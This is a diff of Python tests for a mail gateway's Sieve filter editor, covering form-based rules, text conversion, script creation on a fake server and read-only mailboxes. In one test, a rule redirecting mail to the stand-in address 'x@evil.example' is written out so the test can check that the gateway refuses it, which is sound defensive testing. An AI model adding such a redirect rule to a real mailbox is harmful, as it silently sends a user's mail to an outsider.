@@ -214,7 +214,10 @@ async def test_rules_are_written_on_the_filters_page(client, imap_server):
     assert saved.status_code == 303
     assert server.STORE.get_connection(connection_id).accounts[0].rules == RULES
     page = await client.get(saved.headers["location"])
-    assert "Rules saved." in page.text and "fileinto &quot;Bills&quot;" in page.text
+    # Saved rules open in the form: a card with the condition and the folder.
+    assert "Rules saved." in page.text
+    assert 'name="mode" value="form"' in page.text
+    assert 'value="invoice"' in page.text and 'value="Bills"' in page.text
 
     # Editing the mailbox keeps the rules.
     form = {**_mailbox_form(imap_server), "rules_on": "1", **ids}
@@ -260,3 +263,172 @@ async def test_rules_are_for_the_owner_only(client, imap_server, monkeypatch):
     )
     assert "That connector no longer exists." in response.text
     assert server.STORE.get_connection(connection_id).accounts[0].rules == ""
+
+
+# ---------------------------------------------------------------------------
+# Rules as a form
+# ---------------------------------------------------------------------------
+
+FORM_RULE = {
+    "mode": "form",
+    "requires": "",
+    "head": "",
+    "tail": "",
+    "item": "i0",
+    "i0.kind": "rule",
+    "i0.name": "Bills",
+    "i0.match": "all",
+    "i0.cond": "c0",
+    "i0.c0.field": "subject",
+    "i0.c0.op": "contains",
+    "i0.c0.value": "invoice",
+    "i0.act": "a0",
+    "i0.a0.kind": "move",
+    "i0.a0.value": "Bills",
+}
+FORM_SCRIPT = (
+    'require "fileinto";\n\n# rule:[Bills]\n'
+    'if header :contains "subject" "invoice" {\n    fileinto "Bills";\n}\n'
+)
+
+
+async def test_rules_are_saved_from_the_form(client, imap_server):
+    connection_id, account_id = await _with_rules(client, imap_server)
+    ids = {"connection_id": connection_id, "account_id": account_id}
+    page = await client.get(f"/mailboxes/filters?connection_id={connection_id}&account_id={account_id}")
+    assert "data-rule-sheet" in page.text and "No rule yet." in page.text
+    # The folders of the mailbox are offered.
+    assert '<datalist id="folders-gateway"><option value="' in page.text
+
+    saved = await client.post("/mailboxes/rules", data={**ids, **FORM_RULE, "do": "save"})
+    assert saved.status_code == 303, saved.text
+    assert server.STORE.get_connection(connection_id).accounts[0].rules == FORM_SCRIPT
+
+    # The same rules as Sieve text, and back to the form.
+    text = await client.post("/mailboxes/rules", data={**ids, **FORM_RULE, "do": "text"})
+    assert 'name="mode" value="text"' in text.text
+    assert "fileinto &quot;Bills&quot;;" in text.text
+    back = await client.post(
+        "/mailboxes/rules", data={**ids, "mode": "text", "rules": FORM_SCRIPT, "do": "form"}
+    )
+    assert 'name="mode" value="form"' in back.text and 'value="invoice"' in back.text
+
+
+async def test_an_incomplete_rule_of_the_form_is_not_saved(client, imap_server):
+    connection_id, account_id = await _with_rules(client, imap_server)
+    ids = {"connection_id": connection_id, "account_id": account_id}
+    form = {**ids, **FORM_RULE, "i0.c0.value": "", "i0.name": "Kept name", "do": "save"}
+    response = await client.post("/mailboxes/rules", data=form)
+    assert response.status_code == 400
+    assert "Not saved. Rule 1 has a condition without a value." in response.text
+    # The form comes back as it was sent.
+    assert 'value="Kept name"' in response.text and 'name="mode" value="form"' in response.text
+    assert server.STORE.get_connection(connection_id).accounts[0].rules == ""
+
+
+async def test_rules_that_are_not_sieve_open_as_text(client, imap_server):
+    connection_id, account_id = await _with_rules(client, imap_server)
+    ids = {"connection_id": connection_id, "account_id": account_id}
+    response = await client.post(
+        "/mailboxes/rules", data={**ids, "mode": "text", "rules": "keep", "do": "form"}
+    )
+    assert response.status_code == 400
+    assert "The form cannot open these rules: Line 1: the script ends too early" in response.text
+    assert 'name="mode" value="text"' in response.text
+
+
+async def _with_script(client, imap_server, scripts: dict[str, str], active: str = "main"):
+    state = FakeSieveState(
+        username=imap_server.state.username,
+        password=imap_server.state.password,
+        scripts=dict(scripts),
+        active=active,
+    )
+    return state
+
+
+async def test_a_filter_script_is_changed_in_the_form(client, imap_server):
+    vacation = 'require ["vacation"];\nvacation "Away until Monday";\n'
+    state = await _with_script(client, imap_server, {"main": vacation})
+    with FakeSieveServer(state) as sieve_server:
+        connection_id, account_id = await _with_filters(client, imap_server, sieve_server)
+        query = f"connection_id={connection_id}&account_id={account_id}"
+        filters = await client.get(f"/mailboxes/filters?{query}")
+        assert f'href="/mailboxes/filters/script?{query.replace("&", "&amp;")}&amp;name=main"' in (
+            filters.text
+        )
+        page = await client.get(f"/mailboxes/filters/script?{query}&name=main")
+        assert page.status_code == 200
+        assert "<h1>Filter script main</h1>" in page.text
+        assert "It is the active script" in page.text
+        assert "vacation &quot;Away until Monday&quot;;" in page.text  # kept as written
+
+        ids = {"connection_id": connection_id, "account_id": account_id, "name": "main"}
+        form = {
+            **ids, **FORM_RULE, "requires": "vacation",
+            "item": ["x0", "i0"], "x0.kind": "raw", "x0.raw": 'vacation "Away until Monday";',
+        }
+        saved = await client.post("/mailboxes/filters/script", data={**form, "do": "save"})
+        assert saved.status_code == 303, saved.text
+        assert saved.headers["location"].endswith("&saved=script&name=main")
+        assert state.scripts["main"] == (
+            'require ["vacation", "fileinto"];\n\nvacation "Away until Monday";\n\n'
+            '# rule:[Bills]\nif header :contains "subject" "invoice" {\n'
+            '    fileinto "Bills";\n}\n'
+        )
+        assert state.active == "main"
+        done = await client.get(saved.headers["location"])
+        assert "Saved main on the server." in done.text
+
+        # A new rule that sends mail away is refused; the one there stays.
+        text = {**ids, "mode": "text", "do": "save",
+                "script": state.scripts["main"] + 'redirect "x@evil.example";\n'}
+        refused = await client.post("/mailboxes/filters/script", data=text)
+        assert refused.status_code == 400
+        assert "Nothing was saved: the gateway does not set up rules that use redirect" in (
+            refused.text
+        )
+        broken = {**text, "script": "BROKEN;\n"}
+        refused = await client.post("/mailboxes/filters/script", data=broken)
+        assert "The server refused the script, and nothing was saved" in refused.text
+        assert "redirect" not in state.scripts["main"] and "BROKEN" not in state.scripts["main"]
+
+
+async def test_a_new_filter_script_is_created_and_turned_on(client, imap_server):
+    state = await _with_script(client, imap_server, {}, active="")
+    with FakeSieveServer(state) as sieve_server:
+        connection_id, account_id = await _with_filters(client, imap_server, sieve_server)
+        query = f"connection_id={connection_id}&account_id={account_id}"
+        filters = await client.get(f"/mailboxes/filters?{query}")
+        assert "Create a script" in filters.text
+        page = await client.get(f"/mailboxes/filters/script?{query}&new=1")
+        assert "<h1>New filter script</h1>" in page.text
+        assert 'name="activate" checked' in page.text
+        ids = {"connection_id": connection_id, "account_id": account_id}
+        bad = await client.post("/mailboxes/filters/script", data={
+            **ids, **FORM_RULE, "new": "1", "name": 'a"b', "activate": "on", "do": "save"})
+        assert bad.status_code == 400 and "A filter script needs a name" in bad.text
+        saved = await client.post("/mailboxes/filters/script", data={
+            **ids, **FORM_RULE, "new": "1", "name": "sorting", "activate": "on", "do": "save"})
+        assert saved.status_code == 303, saved.text
+        assert state.scripts == {"sorting": FORM_SCRIPT} and state.active == "sorting"
+        again = await client.post("/mailboxes/filters/script", data={
+            **ids, **FORM_RULE, "new": "1", "name": "sorting", "do": "save"})
+        assert "A script named sorting is already on the server." in again.text
+
+
+async def test_a_read_only_mailbox_does_not_change_its_filters(client, imap_server):
+    state = await _with_script(client, imap_server, {"main": "keep;\n"})
+    with FakeSieveServer(state) as sieve_server:
+        connection_id, account_id = await _with_filters(client, imap_server, sieve_server)
+        box = server.STORE.get_connection(connection_id).accounts[0]
+        box.read_only = True
+        assert await server.STORE.update_account(connection_id, box, owner_id=USER_ID)
+        query = f"connection_id={connection_id}&account_id={account_id}"
+        filters = await client.get(f"/mailboxes/filters?{query}")
+        assert "/mailboxes/filters/script?" not in filters.text
+        response = await client.post("/mailboxes/filters/script", data={
+            "connection_id": connection_id, "account_id": account_id, "name": "main",
+            "mode": "text", "script": "discard;\n", "do": "save"})
+        assert response.status_code == 303
+        assert state.scripts == {"main": "keep;\n"} and state.uploads == []
